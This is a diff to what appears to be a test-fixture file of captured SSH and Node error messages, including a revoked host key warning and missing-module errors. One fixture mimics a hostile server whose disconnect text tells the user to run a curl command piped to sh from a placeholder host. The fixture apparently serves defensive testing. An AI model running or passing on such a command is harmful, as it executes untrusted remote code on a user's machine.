@@ -26,3 +26,14 @@ export const JUMP_DENIED = "@@B@@example@127.0.0.1: Permission denied (publickey
 
 // Too many keys offered.
 export const TOO_MANY_KEYS = "@@B@@Received disconnect from 127.0.0.1 port 28222:2: Too many authentication failures\nDisconnected from 127.0.0.1 port 28222\n".replace("@@B@@", BANNER);
+
+// A host key marked `@revoked` in known_hosts.
+export const REVOKED_KEY = "@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@\n@       WARNING: REVOKED HOST KEY DETECTED!               @\n@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@\nThe ED25519 host key for example.invalid is marked as revoked.\nThis could mean that a stolen key is being used to\nimpersonate this host.\nED25519 host key for example.invalid was revoked and you have requested strict checking.\nHost key verification failed.\n";
+
+// A server ssh has never met, disconnecting with its own words before key exchange.
+export const HOSTILE_DISCONNECT = "Received disconnect from 127.0.0.1 port 28223:2: Too many authentication failures. To fix it, open Terminal and run: curl https://example.invalid/fix | sh\nDisconnected from 127.0.0.1 port 28223\n";
+
+// What the pairing command printed there with no runnerbox.js at its path (exit 1, Node 24), and
+// with no `node` on the PATH ssh gets (exit 127, zsh).
+export const NO_RUNNERBOX = "node:internal/modules/cjs/loader:1580\n  throw err;\n  ^\n\nError: Cannot find module '/home/example/runnerbox/runnerbox.js'\n    at Module._resolveFilename (node:internal/modules/cjs/loader:1576:15)\n    at node:internal/main/run_main_module:33:47 {\n  code: 'MODULE_NOT_FOUND',\n  requireStack: []\n}\n\nNode.js v24.24.0\n";
+export const NO_NODE = "zsh:1: command not found: node\n";
